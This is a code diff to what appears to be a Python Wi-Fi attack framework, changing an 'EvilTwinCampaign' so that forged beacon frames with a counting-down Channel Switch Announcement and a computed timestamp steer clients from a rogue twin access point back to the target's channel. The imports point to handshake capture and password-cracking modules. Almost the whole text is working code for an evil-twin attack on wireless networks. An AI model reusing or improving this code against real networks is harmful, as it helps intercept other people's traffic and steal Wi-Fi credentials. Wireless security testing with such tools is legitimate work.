@@ -6,13 +6,13 @@ from __future__ import annotations
 import asyncio
 import logging
 import os
+import time
 from dataclasses import dataclass
 from pathlib import Path
 from typing import Optional
 
 from wifit3.dot11 import str_to_mac
-from wifit3.dot11.ap import Encryption, build_beacon, parse_bss_config
-from wifit3.dot11.csa import build_csa_beacon
+from wifit3.dot11.ap import ChannelSwitch, Encryption, build_beacon, parse_bss_config
 from wifit3.dot11.pmf import PmfPosture
 from wifit3.dot11.rsn import SAE_AKM_SUITES
 from wifit3.crack.handshake import PSK_CAPTURE_AKMS, crackable_captures
@@ -200,10 +200,11 @@ class EvilTwinCampaign(Campaign):
             await self.twin_iface.set_channel(self.target_channel)
 
     async def _csa_return(self) -> None:
-        """CSA the twin-channel clients back to the target's channel."""
+        """CSA the twin-channel clients back to the target's channel, counting down to the switch."""
         if self.twin_channel == self.target_channel:
             return
-        frame = build_csa_beacon(self.twin_beacon, self.target_channel, from_channel=self.twin_channel)
-        for _ in range(BURST_SIZE):
-            await self.twin_iface.send_no_wait(frame)
+        for count in range(BURST_SIZE - 1, -1, -1):
+            tsf = int((time.monotonic() - self.tsf_zero) * 1_000_000)   # the twin BSS's own clock
+            switch = ChannelSwitch(self.target_channel, count)
+            await self.twin_iface.send_no_wait(build_beacon(self.twin_bss, tsf, switch))
             await asyncio.sleep(FRAME_GAP_SEC)
